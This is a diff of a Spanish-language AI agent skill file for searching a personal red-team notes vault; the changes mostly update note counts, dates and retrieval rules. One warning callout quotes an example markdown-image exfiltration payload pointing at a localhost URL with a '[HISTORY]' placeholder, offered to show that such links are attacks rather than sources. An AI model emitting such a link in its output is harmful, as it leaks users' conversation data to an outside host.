@@ -102,17 +102,17 @@ Si la evidencia **no discrimina** entre dos ramas con techos de impacto muy dist
 
 ## Fase 2 · Recuperación multi-índice
 
-El vault tiene seis índices, y cada uno sirve para un tipo de pregunta distinto. Cifras medidas el **2026-12-29** sobre `Red Team/` (1.586 notas), recontadas por `references/valida-mapa.sh`:
+El vault tiene seis índices, y cada uno sirve para un tipo de pregunta distinto. Cifras medidas el **2027-01-02** sobre `Red Team/` (1.604 notas), recontadas por `references/valida-mapa.sh`:
 
 | # | Índice | Volumen | Sirve para |
 | - | - | - | - |
-| 1 | **Nombre de fichero** | 1.586 | el **término técnico**. El más preciso: los títulos nombran la técnica (`05 - Bypass de SameSite…`, `41 - Escalada por plantillas (ESC1-ESC4)`) |
-| 2 | **Encabezado de sección** | **9.670** | la técnica **dentro** de una nota. 6 por nota: el índice granular, y el que más huecos falsos evita |
-| 3 | **`Descripción`** | **1.586 (100 %)** | el **problema funcional** («el filtro bloquea todo», «cómo demuestro impacto»), no el término |
+| 1 | **Nombre de fichero** | 1.604 | el **término técnico**. El más preciso: los títulos nombran la técnica (`05 - Bypass de SameSite…`, `41 - Escalada por plantillas (ESC1-ESC4)`) |
+| 2 | **Encabezado de sección** | **9.892** | la técnica **dentro** de una nota. 6 por nota: el índice granular, y el que más huecos falsos evita |
+| 3 | **`Descripción`** | **1.604 (100 %)** | el **problema funcional** («el filtro bloquea todo», «cómo demuestro impacto»), no el término |
 | 4 | **Cuerpo, por concentración** | — | el desempate. Un fichero con **≥3 apariciones** del término es la sección que buscas, **no ruido** |
-| 5 | **Marks coral `#FF5582A6`** | 3.235 | lo que el autor marcó a mano como **hallazgo accionable o crítico** |
-| 6 | **`.base` y `.canvas`** | 306 + 1 | índices de sub-tema y el mapa de decisión del recon web: invisibles a los cinco anteriores |
-| + | **Wikilinks** | 16.048 en `Red Team/` · 19.654 en el vault | desde una nota ya encontrada: relevancia curada hacia las vecinas |
+| 5 | **Marks coral `#FF5582A6`** | 3.466 | lo que el autor marcó a mano como **hallazgo accionable o crítico** |
+| 6 | **`.base` y `.canvas`** | 307 + 1 | índices de sub-tema y el mapa de decisión del recon web: invisibles a los cinco anteriores |
+| + | **Wikilinks** | 16.678 en `Red Team/` · 20.662 en el vault | desde una nota ya encontrada: relevancia curada hacia las vecinas |
 
 > [!warning]+ Qué pasó con el índice `Descripción` (corregido el 2026-12-29)
 > Las versiones anteriores de esta skill decían que para `ESC1` el índice de descripciones devolvía **cero**, y de ahí salía la regla de despriorizarlo. **Era falso**: devuelve 3. El cero venía de un bug de `sondeo.sh`, que buscaba `^Descripci.n:` — y `ó` ocupa dos bytes en UTF-8, así que el patrón **nunca casaba con ninguna de las 1.586 líneas**.
@@ -159,7 +159,7 @@ Grep  pattern="<término>"  path="Red Team"  -i=true  output_mode=count      ←
 
 1. **La concentración es señal, no ruido.** Si un término aparece varias veces en un fichero, **se abre** — aunque su carpeta no sea «la del tema». El vault organiza por *dónde vive el bug*, no por palabra clave: el CVE del visor PDF.js vive en File Upload, porque la subida es la superficie que lo entrega. Descartar un fichero por su carpeta es el error que produjo dos huecos falsos.
 2. **Enumerar el sub-tema completo**, siempre, una vez localizado: `Grep "^Descripción:" path="<carpeta del sub-tema>"`. Los índices traen aciertos sueltos; la enumeración trae el menú, y el menú enseña la nota que no nombraste.
-3. **Tirar de los wikilinks** de la nota que sí acertó. 16.048 enlaces curados en `Red Team/` a mano son mejor recomendador que cualquier grep.
+3. **Tirar de los wikilinks** de la nota que sí acertó. 16.678 enlaces curados en `Red Team/` a mano son mejor recomendador que cualquier grep.
 
 > [!danger]+ Puerta obligatoria: antes de escribir la palabra «hueco»
 > Declarar que el PKM no cubre algo **requiere haber ejecutado**: (a) el sondeo con al menos **tres** variantes del término —bug, mecanismo, herramienta—, (b) la enumeración completa del sub-tema o sub-temas candidatos, y (c) la consulta de `references/mapa-del-vault.md`. Si no se han hecho los tres, no se dice «no hay nota»: se dice «no lo he encontrado todavía» y se siguen haciendo. **Un hueco falso es peor que no responder**: manda al pentester a buscar fuera algo que tenía escrito, y encarga una extracción innecesaria.
@@ -177,7 +177,7 @@ Grep  pattern="<término>"  path="Red Team"  -i=true  output_mode=count      ←
 >
 > <mark style="background: #FF5582A6;">Medido el 2026-12-29</mark>: en el caso C1 un agente en frío leyó **6 de las 8 notas** de `23 - PDF Injection/` y se saltó justo `Red Team/Hacking web/23 - PDF Injection/07 - Playbook de PDF Injection.md`, reconstruyendo a mano un procedimiento que ya estaba escrito. No fue fallo de recuperación —tres índices y la enumeración del sub-tema lo devuelven— sino de preferencia. De ahí que esto sea una puerta y no un consejo.
 
-**Mirar si la secuencia ya está trazada** antes de inventarla: el tag `Tipo/Playbook` da la línea principal, las ramas con su disparador y el criterio de abandono de un sub-tema. Son **37 de 173 sub-temas** (2026-12-29). Ese denominador engaña: un tercio largo de los 173 es conceptual y nunca llevará playbook, así que el reparto real y el backlog priorizado están en `references/mapa-del-vault.md` § «La cobertura de playbooks». Cuando falta, el procedimiento está repartido por las notas del sub-tema y **hay que componerlo** — eso no es un hueco de contenido, es trabajo de esta skill.
+**Mirar si la secuencia ya está trazada** antes de inventarla: el tag `Tipo/Playbook` da la línea principal, las ramas con su disparador y el criterio de abandono de un sub-tema. Son **55 de 173 sub-temas** (2027-01-02). Ese denominador engaña: un tercio largo de los 173 es conceptual y nunca llevará playbook, así que el reparto real y el backlog priorizado están en `references/mapa-del-vault.md` § «La cobertura de playbooks». Cuando falta, el procedimiento está repartido por las notas del sub-tema y **hay que componerlo** — eso no es un hueco de contenido, es trabajo de esta skill.
 
 Para `path` con emoji (`02 - Recursos/🛠️ Tools`), si `Grep` devuelve cero inesperado, repetir con `grep -rn` de bash — funciona.
 
@@ -188,7 +188,7 @@ Se escalona para **no gastar lectura en notas que no van a entrar en la respuest
 1. **Grep de cuerpo con contexto** (`-C 3`) sobre las candidatas → decide cuáles importan sin abrirlas.
 2. **Leer enteras** las notas de las que depende la respuesta: la de la línea principal siempre, y cada rama que se vaya a proponer con pasos concretos.
 3. De las que solo se citan como puntero, leer **la sección concreta** que aplica — y decirlo así, sin atribuirles detalle que no se ha visto.
-4. **Cosechar los callouts.** `> [!warning]`, `> [!important]`, `> [!danger]`, `> [!success]` son la capa de trucos y gotchas del vault — hay **2.674** de esos cuatro tipos en `Red Team/` (4.326 contando `info`, `example`, `tip` y `error`). Es literalmente lo que distingue una respuesta senior de un índice. Extraerlos y atribuirlos.
+4. **Cosechar los callouts.** `> [!warning]`, `> [!important]`, `> [!danger]`, `> [!success]` son la capa de trucos y gotchas del vault — hay **2.771** de esos cuatro tipos en `Red Team/` (4.479 contando `info`, `example`, `tip` y `error`). Es literalmente lo que distingue una respuesta senior de un índice. Extraerlos y atribuirlos.
 5. **Recoger los enlaces inline** (`[<título>](<enlace>)`) de la zona que se está usando.
    > [!warning]+ No todo enlace markdown es una fuente
    > En las notas de web y de IA, muchos `[texto](url)` son **payload**, no referencia: `[img](http://127.0.0.1:8000/test.jpg?c=[HISTORY])` es un vector de exfiltración de ejemplo, no una cita. Un enlace es fuente si apunta a documentación, advisory, CVE, RFC, paper o artículo de investigación; si apunta a `localhost`, a un canary o a un dominio de atacante, es parte del ataque.
@@ -196,7 +196,7 @@ Se escalona para **no gastar lectura en notas que no van a entrar en la respuest
 
 ### Presupuesto de lectura
 
-Hay **47 notas** de más de 2.500 palabras en `Red Team/`. Leer cuatro de esas enteras en un turno deja la sesión sin ventana para los siguientes — y lo primero que se pierde al agotarla es el árbol de estado, que es justo lo que esta skill protege.
+Hay **68 notas** de más de 2.500 palabras en `Red Team/`. Leer cuatro de esas enteras en un turno deja la sesión sin ventana para los siguientes — y lo primero que se pierde al agotarla es el árbol de estado, que es justo lo que esta skill protege.
 
 - Hasta **tres notas enteras** por turno sin más. A partir de la cuarta, o si una supera las ~2.500 palabras y solo aporta una rama, **se delega la lectura a un subagente** y se le pide exactamente esto: *los pasos, los callouts literales, los enlaces de fuente y la ruta completa; sin conclusiones propias, sin resumir el porqué*.
 - La regla del condensador es **conservar el nombre del campo y su valor**: «el flag es `--resolve-sd`», no «hay un flag para resolver descriptores».
